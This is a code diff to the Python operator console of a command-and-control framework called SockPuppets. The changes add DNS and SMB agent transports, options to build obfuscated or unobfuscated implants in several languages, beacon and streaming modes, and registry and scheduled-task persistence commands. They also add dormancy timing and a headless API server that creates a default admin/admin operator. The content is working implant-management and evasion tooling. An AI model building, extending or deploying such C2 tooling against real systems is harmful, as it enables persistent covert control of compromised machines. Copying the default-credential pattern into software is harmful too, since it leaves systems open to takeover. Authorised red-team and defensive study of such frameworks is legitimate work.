@@ -436,15 +436,17 @@ class SockPuppetsCLI(cmd.Cmd):
                     if current_agent and current_agent.mode == 'beacon':
                         current_results = self.server.get_agent_results(agent_id, clear=False)
                         if len(current_results) > last_result_count:
-                            new_results = current_results[last_result_count:]
-                            for res in new_results:
+                            shown = list(current_results[last_result_count:])
+                            for res in shown:
                                 cmd_text = res.get('command', 'Unknown')
                                 output = res.get('output', '')
                                 print(f"\n\033[1;32m[+] Result for: {cmd_text}\033[0m")
                                 print(output)
                                 print(f"\033[1;33magent[{agent_id}]>\033[0m ", end='', flush=True)
-                            last_result_count = len(current_results)
-                            self.server.get_agent_results(agent_id, clear=True)
+                            shown_ids = {id(res) for res in shown}
+                            current_agent.pending_results = [
+                                res for res in current_agent.pending_results if id(res) not in shown_ids
+                            ]
                             last_result_count = 0
                 except Exception:
                     pass
@@ -511,7 +513,7 @@ class SockPuppetsCLI(cmd.Cmd):
 
                             with open(bof_path, 'rb') as f:
                                 bof_data = base64.b64encode(f.read()).decode()
-                            bof_args = base64.b64encode(parse_bof_args(bof_cli_args)).decode()
+                            bof_args = parse_bof_args(bof_cli_args)
 
                             print(f"[*] Loading BOF: {os.path.basename(bof_path)}")
                             if bof_cli_args:
@@ -826,31 +828,29 @@ class SockPuppetsCLI(cmd.Cmd):
                             print(f"[-] Error: {str(e)}")
                         continue
 
-                    if command.lower().startswith('dormant '):
+                    if command.lower().startswith('dormant'):
                         parts = command.split()
                         if len(parts) != 2:
-                            print("[-] Usage: dormant <hours>")
+                            print("[-] Usage: dormant <duration>  (hours, or 1h / 30m / 90s)")
                             continue
                         try:
-                            hours = float(parts[1])
+                            hours = _parse_duration_hours(parts[1])
                             if hours <= 0:
-                                print("[-] Hours must be positive")
+                                print("[-] Duration must be positive")
                                 continue
                             dormant_cmd = f"__dormant:{hours}"
                             current_agent = self.server.agents.get(agent_id)
                             if current_agent and current_agent.mode == 'beacon':
                                 print("[*] Waiting for beacon to check in...")
-                                timeout = 65
-                            else:
-                                timeout = 15
+                            timeout = 70
                             future = asyncio.run_coroutine_threadsafe(
                                 self.server.send_command_to_agent(agent_id, dormant_cmd),
                                 self.loop
                             )
                             result = future.result(timeout=timeout)
-                            print(f"[+] Agent entering dormancy for {hours}h — it will resume automatically")
+                            print(f"[+] {result}")
                         except ValueError:
-                            print("[-] Invalid hours value")
+                            print("[-] Invalid duration. Use hours, 1h, 30m, or 90s")
                         except Exception as e:
                             print(f"[-] Error: {str(e)}")
                         continue
@@ -859,15 +859,15 @@ class SockPuppetsCLI(cmd.Cmd):
                         parts = command.split(None, 1)
                         args = parts[1] if len(parts) > 1 else ''
                         if args and args not in ('run', 'reg', 'registry', 'schtask', 'task', 'remove', 'clean'):
-                            print("[-] Usage: persist [run|schtask|remove]")
+                            print("[-] Usage: persist [run|reg|schtask|remove]")
                             continue
-                        persist_cmd = f"persist {args}".strip()
+                        persist_cmd = f"__px:persist:{args}" if args else "__px:persist"
                         try:
                             future = asyncio.run_coroutine_threadsafe(
                                 self.server.send_command_to_agent(agent_id, persist_cmd),
                                 self.loop
                             )
-                            result = future.result(timeout=15)
+                            result = future.result(timeout=70)
                             print(f"[+] {result}")
                         except Exception as e:
                             print(f"[-] Error: {str(e)}")
@@ -888,7 +888,7 @@ class SockPuppetsCLI(cmd.Cmd):
                     current_agent = self.server.agents.get(agent_id)
                     if current_agent and current_agent.mode == 'streaming':
                         print("[*] Executing command...")
-                        timeout = 65 if current_agent.is_http() else 35
+                        timeout = 70
                         result = future.result(timeout=timeout)
                         print(result)
                     else:
@@ -912,8 +912,10 @@ class SockPuppetsCLI(cmd.Cmd):
             print("[-] Usage: generate <host> <port> [options]")
             print("    Options:")
             print("      --lang=LANG            Language: python, go, rust, csharp, c, powershell, all")
-            print("      --transport=TYPE       Transport: websocket, http, https (default: websocket)")
+            print("      --transport=TYPE       Transport: websocket, http, https, dns, smb (default: websocket)")
             print("      --beacon               Enable beacon mode")
+            print("      --stream               Streaming mode (HTTP/HTTPS/DNS/SMB default to beacon)")
+            print("      --no-obfuscate         Disable string obfuscation (debug builds)")
             print("      --interval=N           Beacon interval in seconds")
             print("      --jitter=N             Beacon jitter percentage (0-100)")
             print("      --os=OS                Target OS (auto, windows, linux, macos)")
@@ -993,6 +995,8 @@ class SockPuppetsCLI(cmd.Cmd):
         bof = False
         obfuscation = None
         evasion_all = False
+        obfuscate = True
+        stream_explicit = False
         env_hostname = ''
         env_domain = ''
         env_mac = ''
@@ -1045,10 +1049,10 @@ class SockPuppetsCLI(cmd.Cmd):
                 val = get_value('--transport')
                 if val is None:
                     return
-                if val in ['websocket', 'ws', 'http', 'https']:
+                if val in ['websocket', 'ws', 'http', 'https', 'dns', 'smb']:
                     transport = 'websocket' if val == 'ws' else val
                 else:
-                    print(f"[-] Invalid transport: {val}. Use: websocket, http, https")
+                    print(f"[-] Invalid transport: {val}. Use: websocket, http, https, dns, smb")
                     return
             elif arg.startswith('--interval'):
                 val = get_value('--interval')
@@ -1220,6 +1224,14 @@ class SockPuppetsCLI(cmd.Cmd):
                 if val is None:
                     return
                 env_string = val
+            elif arg == '--stream':
+                beacon_mode = False
+                stream_explicit = True
+            elif arg == '--no-obfuscate':
+                obfuscate = False
+            elif arg.startswith('--'):
+                print(f"[-] Unknown option: {arg}")
+                return
             elif host is None:
                 host = arg
             elif port is None:
@@ -1249,8 +1261,8 @@ class SockPuppetsCLI(cmd.Cmd):
             if obfuscation is None:
                 obfuscation = 'dynamic'
 
-        # HTTP/HTTPS agents default to beacon mode (use --stream to override)
-        if transport in ('http', 'https') and not beacon_mode:
+        # HTTP-family agents default to beacon mode unless --stream was set
+        if transport in ('http', 'https', 'dns', 'smb') and not beacon_mode and not stream_explicit:
             beacon_mode = True
 
         print(f"[*] Generating agents for {host}:{port}...")
@@ -1260,6 +1272,8 @@ class SockPuppetsCLI(cmd.Cmd):
         if beacon_mode:
             jitter_text = f" ±{beacon_jitter}%" if beacon_jitter > 0 else ""
             print(f"[*] Beacon mode enabled ({beacon_interval}s{jitter_text} interval)")
+        else:
+            print("[*] Streaming mode")
         if target_os != 'auto':
             print(f"[*] Target OS: {target_os}")
         if multi_os:
@@ -1376,6 +1390,9 @@ class SockPuppetsCLI(cmd.Cmd):
                 results['csharp'] = f"Error: {e}"
 
         if lang in ('python', 'all'):
+            # python must not cross-compile every language. all still emits the
+            # script formats that have no dedicated branch (js, hta).
+            script_only = ['python'] if lang == 'python' else ['python', 'javascript', 'hta']
             results.update(generator.generate_all(
                 c2_host=host, c2_port=port, encryption_key=key,
                 beacon_mode=beacon_mode, beacon_interval=beacon_interval, beacon_jitter=beacon_jitter,
@@ -1386,7 +1403,8 @@ class SockPuppetsCLI(cmd.Cmd):
                 inject=inject, inject_target=inject_target,
                 sleep_obf=sleep_obf, idle_encrypt=idle_encrypt, profile=profile,
                 redirector=redirector, bof=bof,
-                obfuscation=obfuscation,
+                obfuscation=obfuscation, obfuscate=obfuscate,
+                only=script_only,
             ))
 
         if lang in ('powershell', 'all'):
@@ -1669,11 +1687,12 @@ class SockPuppetsCLI(cmd.Cmd):
 
         print("\n\033[1mServer Commands:\033[0m")
         print("=" * 70)
-        print("  \033[1mstart [host] [port] [--key=K]\033[0m             - Start WebSocket listener")
+        print("  \033[1mstart [ws] [host] [port] [--key=K]\033[0m        - Start WebSocket listener")
         print("  \033[1mstart http [host] [port]\033[0m                  - Start HTTP listener")
         print("  \033[1mstart https [host] [port] [--cert=C]\033[0m     - Start HTTPS listener")
+        print("  \033[1mstart dns|smb [host] [port]\033[0m               - Start DNS or SMB listener")
         print("  \033[1mlisteners\033[0m                                 - List active listeners")
-        print("  \033[1mstop [ws|http|https]\033[0m                      - Stop listener(s)")
+        print("  \033[1mstop [ws|http|https|dns|smb]\033[0m              - Stop listener(s)")
         print()
         print("\033[1mAgent Commands:\033[0m")
         print("=" * 70)
@@ -1695,8 +1714,9 @@ class SockPuppetsCLI(cmd.Cmd):
         print()
         print("\033[1mGenerate Options:\033[0m")
         print("=" * 70)
-        print("  \033[1m--transport=TYPE\033[0m       Transport: websocket, http, https")
-        print("  \033[1m--beacon\033[0m              Enable beacon mode (stealth)")
+        print("  \033[1m--transport=TYPE\033[0m       Transport: websocket, http, https, dns, smb")
+        print("  \033[1m--beacon / --stream\033[0m    Beacon (default for HTTP-family) or streaming")
+        print("  \033[1m--no-obfuscate\033[0m         Disable string obfuscation")
         print("  \033[1m--interval=N\033[0m          Beacon check-in interval in seconds")
         print("  \033[1m--jitter=N\033[0m            Beacon jitter percentage (0-100)")
         print("  \033[1m--compile\033[0m             Compile Python agent to executable")
@@ -1772,6 +1792,53 @@ class SockPuppetsCLI(cmd.Cmd):
         print()
 
 
+def _parse_duration_hours(text: str) -> float:
+    """Accept 1.5, 1h, 30m, or 90s and return hours."""
+    text = text.strip().lower()
+    if text.endswith('h'):
+        return float(text[:-1])
+    if text.endswith('m'):
+        return float(text[:-1]) / 60.0
+    if text.endswith('s'):
+        return float(text[:-1]) / 3600.0
+    return float(text)
+
+def run_headless(port: int = 13337):
+    """Run the C2 and API without the interactive CLI."""
+    loop = asyncio.new_event_loop()
+    asyncio.set_event_loop(loop)
+    from server import SockPuppetsServer
+    from gui.auth import operators
+    from gui import start_gui
+
+    server = SockPuppetsServer()
+    if len(operators) == 0:
+        operators.add("admin", "admin", must_change=True)
+        print("[+] Default operator created — username: admin / password: admin")
+        print("[!] Password change required on first login")
+    start_gui(server, port)
+    import socket
+    bound = False
+    deadline = time.time() + 5
+    while time.time() < deadline:
+        with socket.socket() as sock:
+            sock.settimeout(0.2)
+            if sock.connect_ex(("127.0.0.1", port)) == 0:
+                bound = True
+                break
+        time.sleep(0.1)
+    if not bound:
+        print(f"[-] API did not bind on port {port}")
+        sys.exit(1)
+    print(f"[*] SockPuppets server running. API on http://0.0.0.0:{port}")
+    print("[*] No listeners yet. Start one from the GUI or a connected client.")
+    try:
+        loop.run_forever()
+    except KeyboardInterrupt:
+        print("\n[*] Stopped.")
+        sys.exit(0)
+
+
 def main():
     """Main entry point"""
     import argparse
@@ -1785,7 +1852,14 @@ def main():
                         help='Start Textual TUI instead of CLI')
     parser.add_argument('--connect', type=str, metavar='HOST:PORT',
                         help='Connect to a remote SockPuppets server')
+    parser.add_argument('--server', nargs='?', const=13337, type=int, metavar='PORT',
+                        help='Run the API without the interactive CLI (default port: 13337)')
     args = parser.parse_args()
+
+    if args.server is not None:
+        run_headless(args.server)
+        return
+
 
     if args.tui:
         try:
